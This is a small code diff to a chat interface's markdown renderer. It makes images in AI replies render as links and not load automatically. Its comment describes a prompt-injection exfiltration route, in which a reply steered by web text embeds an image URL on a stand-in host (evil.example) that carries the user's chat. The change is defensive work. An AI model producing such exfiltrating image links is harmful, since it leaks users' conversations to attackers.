@@ -117,6 +117,19 @@ const MARKDOWN_COMPONENTS: Components = {
       </a>
     );
   },
+
+  // Images in a reply are shown as a link, never loaded automatically. A reply can be steered by
+  // text from a web page, and an image address like https://evil.example/?q=<your chat> would
+  // otherwise send data to that site as soon as the reply appears.
+  img({ src, alt }) {
+    const url = typeof src === 'string' && /^https:\/\//i.test(src) ? src : null;
+    if (!url) return alt ? <span>{alt}</span> : null;
+    return (
+      <a href={url} target="_blank" rel="noopener noreferrer nofollow" referrerPolicy="no-referrer">
+        {alt || 'Image'} (opens in a new tab)
+      </a>
+    );
+  },
 };
 // ---- Citations ----
 // Models cite web results as [1], [2] or [1, 2]. They become small numbered badges that open the
